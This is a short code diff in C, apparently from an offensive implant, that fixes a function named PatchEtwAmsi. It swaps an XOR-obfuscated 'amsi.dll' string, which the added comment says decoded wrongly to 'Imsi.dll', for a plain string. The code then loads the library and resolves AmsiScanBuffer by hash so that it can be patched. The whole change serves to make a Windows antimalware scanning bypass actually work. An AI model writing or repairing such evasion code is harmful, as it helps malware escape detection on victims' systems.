@@ -57,10 +57,9 @@ static void PatchEtwAmsi()
 		}
 	}
 
-	CHAR amsi_c[13];
-	amsi_c[0] = 0x1C; amsi_c[1] = 0x38; amsi_c[2] = 0x26; amsi_c[3] = 0x3C;
-	amsi_c[4] = 0x7B; amsi_c[5] = 0x31; amsi_c[6] = 0x39; amsi_c[7] = 0x39;
-	amsi_c[8] = 0;
+	// Plain text on purpose: the previous raw bytes decoded to "Imsi.dll" (a typo in
+	// the first byte), so LoadLibraryA failed and AMSI was never patched.
+	CHAR amsi_c[9] = { 'a', 'm', 's', 'i', '.', 'd', 'l', 'l', 0 };
 	HMODULE hAmsi = ApiWin->LoadLibraryA(amsi_c);
 	if (hAmsi) {
 		PVOID pAmsiScanBuffer = GetSymbolAddress(hAmsi, 0x6aede52b);
